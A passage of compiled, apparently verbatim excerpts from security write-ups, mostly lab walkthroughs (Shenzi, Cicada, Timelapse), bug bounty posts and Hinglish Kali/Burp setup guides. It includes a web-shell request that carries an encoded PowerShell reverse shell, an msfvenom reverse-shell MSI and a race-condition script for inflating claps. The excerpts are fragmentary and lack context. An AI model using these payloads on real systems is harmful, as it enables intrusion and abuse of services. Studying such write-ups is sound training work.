+└─# nmap -p- -Pn $target -v -T5 --min-rate 1500 --max-rtt-timeout 500ms --max-retries 3 --open -oN nmap.txt && nmap -Pn $target -sVC -v && nmap $target -v --script vuln
+<SNIP>
+PORT     STATE SERVICE       VERSION
+21/tcp   open  ftp           FileZilla ftpd 0.9.41 beta
+| ftp-syst: 
+|_  SYST: UNIX emulated by FileZilla
+80/tcp   open  http          Apache httpd 2.4.43 ((Win64) OpenSSL/1.1.1g PHP/7.4.6)
+|_http-favicon: Unknown favicon MD5: 56F7C04657931F2D0B79371B2D6E9820
+| http-methods: 
+|_  Supported Methods: GET HEAD POST OPTIONS
+| http-title: Welcome to XAMPP
+|_Requested resource was http://192.168.205.55/dashboard/
+|_http-server-header: Apache/2.4.43 (Win64) OpenSSL/1.1.1g PHP/7.4.6
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+443/tcp  open  ssl/http      Apache httpd 2.4.43 ((Win64) OpenSSL/1.1.1g PHP/7.4.6)
+| tls-alpn: 
+|_  http/1.1
+|_http-server-header: Apache/2.4.43 (Win64) OpenSSL/1.1.1g PHP/7.4.6
+| http-methods: 
+|_  Supported Methods: GET HEAD POST OPTIONS
+| ssl-cert: Subject: commonName=localhost
+| Issuer: commonName=localhost
+| Public Key type: rsa
+| Public Key bits: 1024
+| Signature Algorithm: sha1WithRSAEncryption
+| Not valid before: 2009-11-10T23:48:47
+| Not valid after:  2019-11-08T23:48:47
+| MD5:   a0a4:4cc9:9e84:b26f:9e63:9f9e:d229:dee0
+|_SHA-1: b023:8c54:7a90:5bfa:119c:4e8b:acca:eacf:3649:1ff6
+|_ssl-date: TLS randomness does not represent time
+|_http-favicon: Unknown favicon MD5: 6EB4A43CB64C97F76562AF703893C8FD
+| http-title: Welcome to XAMPP
+|_Requested resource was https://192.168.205.55/dashboard/
+445/tcp  open  microsoft-ds?
+3306/tcp open  mysql         MariaDB 10.3.24 or later (unauthorized)
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+```
+
+## 229. Shenzi | Proving Grounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+┌──(root㉿user)-[/home/user]
+└─# nxc smb $target -u 'guest' -p '' --shares
+SMB         192.168.205.55  445    SHENZI           [*] Windows 10 / Server 2019 Build 19041 x64 (name:SHENZI) (domain:shenzi) (signing:False) (SMBv1:False)
+SMB         192.168.205.55  445    SHENZI           [+] shenzi\guest: 
+SMB         192.168.205.55  445    SHENZI           [*] Enumerated shares
+SMB         192.168.205.55  445    SHENZI           Share           Permissions     Remark
+SMB         192.168.205.55  445    SHENZI           -----           -----------     ------
+SMB         192.168.205.55  445    SHENZI           IPC$            READ            Remote IPC
+SMB         192.168.205.55  445    SHENZI           Shenzi          READ         
+┌──(root㉿user)-[/home/user]
+└─# cat /root/.nxc/modules/nxc_spider_plus/192.168.205.55.json
+{
+    "Shenzi": {
+        "passwords.txt": {
+            "atime_epoch": "2020-05-29 14:26:15",
+            "ctime_epoch": "2020-05-27 20:12:05",
+            "mtime_epoch": "2020-05-29 14:26:51",
+            "size": "894 B"
+        },
+        "readme_en.txt": {
+            "atime_epoch": "2020-05-29 14:26:15",
+            "ctime_epoch": "2020-05-18 07:55:45",
+            "mtime_epoch": "2020-05-29 14:26:51",
+            "size": "7.19 KB"
+        },
+        "sess_klk75u2q4rpgfjs3785h6hpipp": {
+            "atime_epoch": "2020-05-28 16:45:09",
+            "ctime_epoch": "2020-05-27 17:48:21",
+            "mtime_epoch": "2020-05-29 14:26:51",
+            "size": "3.79 KB"
+        },
+        "why.tmp": {
+            "atime_epoch": "2020-05-28 16:45:09",
+            "ctime_epoch": "2013-03-30 12:28:59",
+            "mtime_epoch": "2020-05-29 14:26:51",
+            "size": "213 B"
+        },
+        "xampp-control.ini": {
+            "atime_epoch": "2020-05-28 16:45:09",
+            "ctime_epoch": "2020-05-25 19:31:49",
+            "mtime_epoch": "2020-05-29 14:26:51",
+            "size": "178 B"
+        }
+    }
+}
+```
+
+## 230. Shenzi | Proving Grounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+┌──(root㉿user)-[/run/…/user/2024/HTBox/shenzi]
+└─# curl "http://192.168.205.55/shenzi/wp-content/themes/twentytwenty/404.php?0=dir"   
+ Volume in drive C has no label.
+ Volume Serial Number is E24B-9BB9
+ Directory of C:\xampp\htdocs\shenzi\wp-content\themes\twentytwenty
+05/28/2020  09:03 AM    <DIR>          .
+05/28/2020  09:03 AM    <DIR>          ..
+05/28/2020  09:03 AM               269 .stylelintrc.json
+04/29/2026  04:20 PM               856 404.php
+05/28/2020  09:03 AM    <DIR>          assets
+05/28/2020  09:03 AM    <DIR>          classes
+05/28/2020  09:03 AM             3,218 comments.php
+```
+
+## 231. Shenzi | Proving Grounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+┌──(root㉿user)-[/run/…/user/2024/HTBox/shenzi]
+└─# curl "http://192.168.205.55/shenzi/wp-content/themes/twentytwenty/404.php?0=powershell%20-e%20JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACIAMQA5ADIALgAxADYAOAAuADQANQAuADIAMAA4ACIALAA0ADQANAA0ACkAOwAkAHMAdAByAGUAYQBtACAAPQAgACQAYwBsAGkAZQBuAHQALgBHAGUAdABTAHQAcgBlAGEAbQAoACkAOwBbAGIAeQB0AGUAWwBdAF0AJABiAHkAdABlAHMAIAA9ACAAMAAuAC4ANgA1ADUAMwA1AHwAJQB7ADAAfQA7AHcAaABpAGwAZQAoACgAJABpACAAPQAgACQAcwB0AHIAZQBhAG0ALgBSAGUAYQBkACgAJABiAHkAdABlAHMALAAgADAALAAgACQAYgB5AHQAZQBzAC4ATABlAG4AZwB0AGgAKQApACAALQBuAGUAIAAwACkAewA7ACQAZABhAHQAYQAgAD0AIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIAAtAFQAeQBwAGUATgBhAG0AZQAgAFMAeQBzAHQAZQBtAC4AVABlAHgAdAAuAEEAUwBDAEkASQBFAG4AYwBvAGQAaQBuAGcAKQAuAEcAZQB0AFMAdAByAGkAbgBnACgAJABiAHkAdABlAHMALAAwACwAIAAkAGkAKQA7ACQAcwBlAG4AZABiAGEAYwBrACAAPQAgACgAaQBlAHgAIAAkAGQAYQB0AGEAIAAyAD4AJgAxACAAfAAgAE8AdQB0AC0AUwB0AHIAaQBuAGcAIAApADsAJABzAGUAbgBkAGIAYQBjAGsAMgAgAD0AIAAkAHMAZQBuAGQAYgBhAGMAawAgACsAIAAiAFAAUwAgACIAIAArACAAKABwAHcAZAApAC4AUABhAHQAaAAgACsAIAAiAD4AIAAiADsAJABzAGUAbgBkAGIAeQB0AGUAIAA9ACAAKABbAHQAZQB4AHQALgBlAG4AYwBvAGQAaQBuAGcAXQA6ADoAQQBTAEMASQBJACkALgBHAGUAdABCAHkAdABlAHMAKAAkAHMAZQBuAGQAYgBhAGMAawAyACkAOwAkAHMAdAByAGUAYQBtAC4AVwByAGkAdABlACgAJABzAGUAbgBkAGIAeQB0AGUALAAwACwAJABzAGUAbgBkAGIAeQB0AGUALgBMAGUAbgBnAHQAaAApADsAJABzAHQAcgBlAGEAbQAuAEYAbAB1AHMAaAAoACkAfQA7ACQAYwBsAGkAZQBuAHQALgBDAGwAbwBzAGUAKAApAA%3D%3D"
+```
+
+## 232. Shenzi | Proving Grounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+PS C:\Users\shenzi\DEsktop> Import-Module ./PowerUp.ps1
+PS C:\Users\shenzi\DEsktop> Invoke-allChecks
+ServiceName                     : edgeupdate
+Path                            : "C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe" /svc
+ModifiableFile                  : C:\
+ModifiableFilePermissions       : AppendData/AddSubdirectory
+ModifiableFileIdentityReference : NT AUTHORITY\Authenticated Users
+StartName                       : LocalSystem
+AbuseFunction                   : Install-ServiceBinary -Name 'edgeupdate'
+CanRestart                      : False
+Name                            : edgeupdate
+Check                           : Modifiable Service Files
+ServiceName                     : edgeupdate
+Path                            : "C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe" /svc
+ModifiableFile                  : C:\
+ModifiableFilePermissions       : {Delete, GenericWrite, GenericExecute, GenericRead}
+ModifiableFileIdentityReference : NT AUTHORITY\Authenticated Users
+StartName                       : LocalSystem
+AbuseFunction                   : Install-ServiceBinary -Name 'edgeupdate'
+CanRestart                      : False
+Name                            : edgeupdate
+Check                           : Modifiable Service Files
+ServiceName                     : edgeupdatem
+Path                            : "C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe" /medsvc
+ModifiableFile                  : C:\
+ModifiableFilePermissions       : AppendData/AddSubdirectory
+ModifiableFileIdentityReference : NT AUTHORITY\Authenticated Users
+StartName                       : LocalSystem
+AbuseFunction                   : Install-ServiceBinary -Name 'edgeupdatem'
+CanRestart                      : False
+Name                            : edgeupdatem
+Check                           : Modifiable Service Files
+ServiceName                     : edgeupdatem
+Path                            : "C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe" /medsvc
+ModifiableFile                  : C:\
+ModifiableFilePermissions       : {Delete, GenericWrite, GenericExecute, GenericRead}
+ModifiableFileIdentityReference : NT AUTHORITY\Authenticated Users
+StartName                       : LocalSystem
+AbuseFunction                   : Install-ServiceBinary -Name 'edgeupdatem'
+CanRestart                      : False
+Name                            : edgeupdatem
+Check                           : Modifiable Service Files
+ModifiablePath    : C:\Users\shenzi\AppData\Local\Microsoft\WindowsApps
+IdentityReference : SHENZI\shenzi
+Permissions       : {WriteOwner, Delete, WriteAttributes, Synchronize...}
+%PATH%            : C:\Users\shenzi\AppData\Local\Microsoft\WindowsApps
+Name              : C:\Users\shenzi\AppData\Local\Microsoft\WindowsApps
+Check             : %PATH% .dll Hijacks
+AbuseFunction     : Write-HijackDll -DllPath 'C:\Users\shenzi\AppData\Local\Microsoft\WindowsApps\wlbsctrl.dll'
+Check         : AlwaysInstallElevated Registry Key
+AbuseFunction : Write-UserAddMSI
+DefaultDomainName    : SHENZI
+DefaultUserName      : shenzi
+DefaultPassword      : 
+AltDefaultDomainName : 
+AltDefaultUserName   : 
+AltDefaultPassword   : 
+Check                : Registry Autologons
+```
+
+## 233. Shenzi | Proving Grounds | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+┌──(root㉿user)-[/tmp]
+└─# msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.45.208 LPORT=4444 -f msi -o reverse.msi
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 460 bytes
+Final size of msi file: 159744 bytes
+Saved as: reverse.msi
+```
+
+## 234. Unauthenticated API Field Bypass — Leaking Internal Scores, Enterprise Data & User PII.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s 'https://[target]/api-2.0/courses/[course_id]/?fields%5Bcourse%5D=quality_review_process' \
+  -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+```
+
+## 235. Unauthenticated API Field Bypass — Leaking Internal Scores, Enterprise Data & User PII.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s 'https://[target]/api-2.0/courses/[course_id]/?fields%5Bcourse%5D=content_collections' \
+  -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+```
+
+## 236. Unauthenticated API Field Bypass — Leaking Internal Scores, Enterprise Data & User PII.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s 'https://[target]/api-2.0/courses/[course_id]/reviews/?page=1&page_size=1&fields%5Buser%5D=surname,created,locale,permissions' \
+  -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+```
+
+## 237. Unauthenticated API Field Bypass — Leaking Internal Scores, Enterprise Data & User PII.
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -s 'https://[target]/api-2.0/users/[username]/'
+# → {"detail":"You do not have permission to perform this action."}
+```
+
+## 238. How a Fake Image and an Expired Token Made a Server Confess Everything
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+PUT /api/v1/user/profile/avatar
+Authorization: Bearer <session_token>
+Content-Type: multipart/form-data; boundary=----FormBoundary
+```
+
+## 239. HackerOne aur Bugcrowd Pehla Program Choose Karo! (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1️⃣ Browser mein jaao: hackerone.com
+2️⃣ "Sign Up" button click karo
+3️⃣ "Hacker" select karo (Company nahi!)
+4️⃣ Fill karo:
+   → Username: kuch cool rakho (ex: hackermD)
+   → Email: apna valid email
+   → Password: strong password
+5️⃣ Email verify karo ✅
+```
+
+## 240. HackerOne aur Bugcrowd Pehla Program Choose Karo! (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1️⃣ bugcrowd.com pe jaao
+2️⃣ "Sign Up" → "Researcher" select karo
+3️⃣ Details fill karo — same as HackerOne
+4️⃣ "Bugcrowd University" join karo — FREE courses hain!
+5️⃣ Profile complete karo ✅
+```
+
+## 241. HackerOne aur Bugcrowd Pehla Program Choose Karo! (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+❌ Bug mila → immediately report submit kar do
+✅ Pehle PoC ready karo, impact clearly explain karo
+   THEN submit karo!
+```
+
+## 242. Apna Hacker Lab Setup Karo Kali Linux + VirtualBox + Burp Suite (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1️⃣ VirtualBox open karo
+2️⃣ Top menu mein "File" → "Import Appliance" click karo
+3️⃣ Folder icon pe click karo → apni .ova file select karo
+4️⃣ "Next" click karo
+5️⃣ "Import" click karo
+6️⃣ Wait karo... 5-10 minute lagenge ⏳
+7️⃣ Import complete! Kali Linux list mein dikh jayega ✅
+```
+
+## 243. Apna Hacker Lab Setup Karo Kali Linux + VirtualBox + Burp Suite (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1️⃣ VirtualBox mein "Kali Linux" select karo
+2️⃣ Green "Start" button dabaao ▶️
+3️⃣ Ek nayi window khulegi — yahi tumhara virtual computer hai!
+4️⃣ Login screen aayegi
+```
+
+## 244. Apna Hacker Lab Setup Karo Kali Linux + VirtualBox + Burp Suite (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+NORMAL:
+Browser  →  Request  →  Server
+Browser  ←  Response  ←  Server
+BURP SUITE KE SAATH:
+Browser → Request → [BURP SUITE] → Server
+Browser ← Response ← [BURP SUITE] ← Server
+                          ↕
+                    Tum dekh sakte ho
+                    aur edit kar sakte ho!
+```
+
+## 245. Apna Hacker Lab Setup Karo Kali Linux + VirtualBox + Burp Suite (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1️⃣ "Temporary project" select karo → "Next"
+2️⃣ "Use Burp defaults" select karo → "Start Burp"
+3️⃣ Burp Suite khul jayega! 🎉
+```
+
+## 246. Apna Hacker Lab Setup Karo Kali Linux + VirtualBox + Burp Suite (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1️⃣ Firefox open karo
+2️⃣ Address bar mein likho: about:preferences
+3️⃣ "Network Settings" section mein jaao
+4️⃣ "Settings" button click karo
+5️⃣ "Manual proxy configuration" select karo
+6️⃣ HTTP Proxy: 127.0.0.1 | Port: 8080
+7️⃣ "Also use this proxy for HTTPS" check karo
+8️⃣ "OK" click karo ✅
+```
+
+## 247. Apna Hacker Lab Setup Karo Kali Linux + VirtualBox + Burp Suite (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1️⃣ Burp Suite mein "Proxy" → "Options" mein jaao
+2️⃣ Firefox mein jaao: http://burp
+3️⃣ "CA Certificate" download karo
+4️⃣ Firefox → Preferences → "View Certificates"
+5️⃣ "Import" → downloaded certificate select karo
+6️⃣ Dono checkboxes tick karo → OK ✅
+```
+
+## 248. Apna Hacker Lab Setup Karo Kali Linux + VirtualBox + Burp Suite (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+1. Kali Linux mein Burp Suite open karo
+2. "Proxy" tab → "Intercept is ON" karo
+3. Firefox mein jaao: http://google.com
+4. Burp Suite mein request DIKHE — SUCCESS! ✅
+5. "Forward" press karo tab page load hoga
+```
+
+## 249. Apna Hacker Lab Setup Karo Kali Linux + VirtualBox + Burp Suite (Hinglish Mein)
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+Solution:
+VirtualBox → Settings → Network
+Adapter 1: NAT select karo ✅
+```
+
+## 250. Cicada | HackTheBox | OSCP Preparation
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+──(root㉿user)-[/home/user]
+└─# cat /root/.nxc/modules/nxc_spider_plus/10.129.231.149.json
+{
+    "HR": {
+        "Notice from HR.txt": {
+            "atime_epoch": "2024-08-28 10:31:48",
+            "ctime_epoch": "2024-03-14 05:29:03",
+            "mtime_epoch": "2024-08-28 10:31:48",
+            "size": "1.24 KB"
+        }
+    }
+}
+```
+
+## 251. ⏱️️ Timelapse — One Certificate. Full Compromise
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+jbrown@Jabaris-MacBook-Pro timelaspe % ls
+10.129.227.113.json
+jbrown@Jabaris-MacBook-Pro timelaspe % cat 10.129.227.113.json
+{
+    "Shares": {
+        "Dev/winrm_backup.zip": {
+            "atime_epoch": "2022-03-04 03:00:38",
+            "ctime_epoch": "2021-10-25 11:48:14",
+            "mtime_epoch": "2021-10-25 17:05:30",
+            "size": "2.55 KB"
+        },
+        "HelpDesk/LAPS.x64.msi": {
+            "atime_epoch": "2021-10-25 11:48:42",
+            "ctime_epoch": "2021-10-25 11:48:42",
+            "mtime_epoch": "2021-10-25 11:55:14",
+            "size": "1.07 MB"
+        },
+        "HelpDesk/LAPS_Datasheet.docx": {
+            "atime_epoch": "2021-10-25 11:48:42",
+            "ctime_epoch": "2021-10-25 11:48:42",
+            "mtime_epoch": "2021-10-25 11:55:14",
+            "size": "101.97 KB"
+        },
+        "HelpDesk/LAPS_OperationsGuide.docx": {
+            "atime_epoch": "2021-10-25 11:48:42",
+            "ctime_epoch": "2021-10-25 11:48:42",
+            "mtime_epoch": "2021-10-25 11:55:14",
+            "size": "626.35 KB"
+        },
+        "HelpDesk/LAPS_TechnicalSpecification.docx": {
+            "atime_epoch": "2021-10-25 11:48:42",
+            "ctime_epoch": "2021-10-25 11:48:42",
+            "mtime_epoch": "2021-10-25 11:55:14",
+            "size": "70.98 KB"
+        }
+    }
+}%
+```
+
+## 252. ⏱️️ Timelapse — One Certificate. Full Compromise
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+HelpDesk/LAPS.x64.msi": {
+            "atime_epoch": "2021-10-25 11:48:42",
+            "ctime_epoch": "2021-10-25 11:48:42",
+            "mtime_epoch": "2021-10-25 11:55:14",
+            "size": "1.07 MB"
+        },
+        "HelpDesk/LAPS_Datasheet.docx": {
+            "atime_epoch": "2021-10-25 11:48:42",
+            "ctime_epoch": "2021-10-25 11:48:42",
+            "mtime_epoch": "2021-10-25 11:55:14",
+            "size": "101.97 KB"
+        },
+        "HelpDesk/LAPS_OperationsGuide.docx": {
+            "atime_epoch": "2021-10-25 11:48:42",
+            "ctime_epoch": "2021-10-25 11:48:42",
+            "mtime_epoch": "2021-10-25 11:55:14",
+            "size": "626.35 KB"
+        },
+        "HelpDesk/LAPS_TechnicalSpecification.docx": {
+            "atime_epoch": "2021-10-25 11:48:42",
+            "ctime_epoch": "2021-10-25 11:48:42",
+            "mtime_epoch": "2021-10-25 11:55:14",
+            "size": "70.98 KB"
+        }
+```
+
+## 253. How I Utilized AI to Discover an Amazon S3 Bucket Takeover Vulnerability in Red Bull’s Bug Bounty…
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import requests
+import time
+API_TOKEN = 'Your_Telegram_Bot_API_Token' 
+CHAT_ID = 'Your_Telegram_Chat_ID'
+GIST_URL = 'https://gist.githubusercontent.com/RedBullSecurity/3eb88debcb01759eccf65ec2b799b340/raw/redbull-bug-bounty-scope-rb-only.txt'
+previous_urls = []
+def send_telegram_message(message):
+    url = f'https://api.telegram.org/bot{API_TOKEN}/sendMessage'
+    data = {'chat_id': CHAT_ID, 'text': message}
+    requests.post(url, data=data)
+while True:
+    response = requests.get(GIST_URL)
+    current_content = response.text
+    current_urls = current_content.splitlines()
+    new_urls = [url for url in current_urls if url not in previous_urls]
+    deleted_urls = [url for url in previous_urls if url not in current_urls]
+    if new_urls:
+        new_message = "New URLs added:\n" + "\n".join(new_urls)
+        send_telegram_message(new_message)
+        previous_urls = current_urls
+    if deleted_urls:
+        deleted_message = "URLs deleted:\n" + "\n".join(deleted_urls)
+        send_telegram_message(deleted_message)
+        previous_urls = current_urls
+    time.sleep(60) # Check every 1 minute
+```
+
+## 254. How I hacked medium and they didn’t pay me
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+function likePost(postId, userId, ClapscountToAdd) {
+//checking whether the user's current claps count is greater than or equal to
+//the specified threshold
+if (userCurrentClapscount[userId] >= ClapscountToAdd) {
+//Increment post Clapscount and decrease user Current Clapscount by the specified
+//amount
+userCurrentClapscount[userId] -= ClapscountToAdd;
+postClapscount[postId] += ClapscountToAdd;
+return `Successfully liked ${ClapscountToAdd}`;
+} else {
+return "User has insufficient Clapscount";}}
+```
+
+## 255. How I hacked medium and they didn’t pay me
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import time
+clapsnum=1111
+gatecount=0
+def handleResponse(req, interesting):
+    if clapsnum == 0:
+      regex_pattern = r'"clapCount":(-?\d+)'
+      matches = re.findall(regex_pattern, req.response)
+      if len(matches) >= 2:
+         TargetClaps = matches[0]
+         TargetClaps = int(TargetClaps)
+         if TargetClaps >= 100:
+            print("added {} claps".format(TargetClaps))
+            print("Script took {} seconds to finish.".format(int(time.time() - start_time)))
+            StopTheEngines()
+         else:
+           print(TargetClaps)
+           loop()
+                                                  
+    table.add(req)
+        
+def group0():
+    global engine0
+    engine0 = RequestEngine(endpoint=target.endpoint,
+                           concurrentConnections=1,
+                           engine=Engine.BURP2
+                           )
+    return engine0
+                            
+def racereqs():
+    global gatecount
+    for i in range(4):
+        clapsnum = 50
+        engine0.queue(target.req, clapsnum, gate="race{}".format(gatecount))
+    engine0.openGate("race{}".format(gatecount))
+    gatecount += 1
+          
+def queueRequests(target, wordlists):
+    global engine
+    engine = RequestEngine(endpoint=target.endpoint,
+                           concurrentConnections=1,
+                           requestsPerConnection=1,
+                           pipeline=False
+                           )
+    return engine                           
+                            
+def group1():
+    global engine1
+    engine1 = RequestEngine(endpoint=target.endpoint,
+                           concurrentConnections=1,
+                           requestsPerConnection=1,
+                           pipeline=False
+                           )
+    return engine1
+group0()    
+group1()
+                               
+def checknum():
+    global clapsnum
+    clapsnum=0
+    engine1.queue(target.req,clapsnum)
+def reset():
+    global clapsnum
+    clapsnum=-1
+    engine1.queue(target.req,clapsnum)
+    
+def loop():
+    reset()
+    racereqs()
+    time.sleep(3)
+    checknum()
+    
+def StopTheEngines():
+    engine.complete()
+    engine0.complete()
+    engine1.complete()
+    
+start_time = time.time()
+reset()
+time.sleep(3)    
+racereqs()
+time.sleep(1)
+checknum()
+```
+
+## 256. Login DoS — That requires simply sending a lot of specially crafted requests
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /login
+Host: www.target.com
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+--snip--
+Content-Length: 123
+username=*****&password=********
+```
+
+## 257. Login DoS — That requires simply sending a lot of specially crafted requests
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+## Summary
+An attacker can cause DoS on the server by sending multiple login requests with long passwords
+## Steps to reproduce
+If you are using some GUI tool, make sure your system is capable enough of that. If not, please keep the character limit lower in the attack else your system will crash.
+- Save the following Python script
+```
+
+## 258. Login DoS — That requires simply sending a lot of specially crafted requests
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+- Adjust the limits as per your system
+- Now, head over to <login_page_url>
+- Capture the login request.
+- Now, set the output of the Python script given above as the payload (in burp/ZAP/caido)
+- Start replaying the request
+- As the length of the payload increases, the response time also increases
+If you want, you can also use the CLI, copy the request as cURL (right click > copy as cURL in all proxies), and modify the request as per your choice (remove garbage, etc). To make the length of the password big, use the following
+```
+
+## 259. How to set up a new Kali Linux virtual machine for Studying | Practicing | Bug Bounty ?
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+cd Downloads
+┌──(recepsec㉿kali)-[~/Downloads]
+└─$ sudo wget https://raw.githubusercontent.com/psbelin/ip_widget/master/ip_widget.sh && sudo chmod 777 ip_widget.sh
+┌──(recepsec㉿kali)-[~/Downloads]
+└─$ ifconfig
+// my adapter is eth0, it can be different for you
+┌──(recepsec㉿kali)-[~/Downloads]
+└─$ ./ip_widget.sh eth0
+```
+
+## 260. Broken Object Level Authorization Vs. Broken Functionality Level Authorization | API Hacking |
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/profiles/457 HTTP/1.1
+Host: example.com
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/118.0
+Accept: application/json, text/plain, /
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Authorization: Bearer xyz
+Origin: <http://example.com>
+Connection: close
+Referer: <http://example.com>
+Cookie: abc
+```
+
+## 261. Broken Object Level Authorization Vs. Broken Functionality Level Authorization | API Hacking |
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+from flask import Flask, request, jsonify
+app = Flask(__name__)
+# Endpoint for fetching user profile
+@app.route('/profile/<id>', methods=['GET'])
+def get_profile(id):
+    # Fetch and return the user profile
+    profile = fetch_user_profile(id)
+    return jsonify(profile)
+def fetch_user_profile(id):
+    # Logic to fetch user profile from the database
+    pass
+if __name__ == '__main__':
+    app.run()
+```
+
+## 262. Broken Object Level Authorization Vs. Broken Functionality Level Authorization | API Hacking |
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+from flask import Flask, request, jsonify
+app = Flask(__name__)
+# Endpoint for fetching user profile
+@app.route('/profile/<id>', methods=['GET'])
+def get_profile(id):
+    # Get the bearer token from the request header
+    bearer_token = request.headers.get('Authorization')
+    # Validate the bearer token and check if it matches the user ID
+    if validate_bearer_token(bearer_token, id):
+        # Fetch and return the user profile
+        profile = fetch_user_profile(id)
+        return jsonify(profile)
+    else:
+        # Unauthorized access
+        return jsonify({'message': 'Unauthorized'}), 401
+def validate_bearer_token(token, id):
+    # Logic to validate the bearer token and check if it matches the user ID
+    # Return True if valid, False otherwise
+    pass
+def fetch_user_profile(id):
+    # Logic to fetch user profile from the database
+    pass
+if __name__ == '__main__':
+    app.run()
+```
+
+## 263. Broken Object Level Authorization Vs. Broken Functionality Level Authorization | API Hacking |
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /api/Feedbacks/ HTTP/1.1
+Host: 10.10.34.218
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/118.0
+Accept: application/json, text/plain, */*
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9
+Content-Type: application/json
+Content-Length: 89
+Origin: [<http://10.10.34.218>](<http://10.10.34.218/>)
+Connection: close
+Referer: <http://10.10.34.218/>
+Cookie: io=o6ut3yUMxyjabtPrAAAA; language=en; token=eyJ0eXAiOiJKV
+{"UserId":18,
+"captchaId":1,
+"captcha":"17",
+"comment":"good (***t_a@gmail.com)",
+"rating":4}
+```
+
+## 264. Broken Object Level Authorization Vs. Broken Functionality Level Authorization | API Hacking |
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /api/Feedbacks/ HTTP/1.1
+Host: 10.10.34.218
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/118.0
+Accept: application/json, text/plain, */*
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate, br
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9
+Content-Type: application/json
+Content-Length: 89
+Origin: [<http://10.10.34.218>](<http://10.10.34.218/>)
+Connection: close
+Referer: <http://10.10.34.218/>
+Cookie: io=o6ut3yUMxyjabtPrAAAA; language=en; token=eyJ0eXAiOiJKV
+{"UserId":18,
+"captchaId":1,
+"captcha":"17",
+"comment":"good (***t_a@gmail.com)",
+"rating":4}
+```
+
+## 265. Broken Object Level Authorization Vs. Broken Functionality Level Authorization | API Hacking |
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+# Function to get the user's role (this would involve authentication)
+def get_user_role():
+    user = request.headers.get("Authorization")
+    return user_roles.get(user, "guest")  # Default to "guest" role for unauthenticated users
+# Middleware to check user authentication and authorization
+def authenticate_and_authorize():
+    user_role = get_user_role()
+    # For non-admin users, only POST requests for feedback submission are allowed
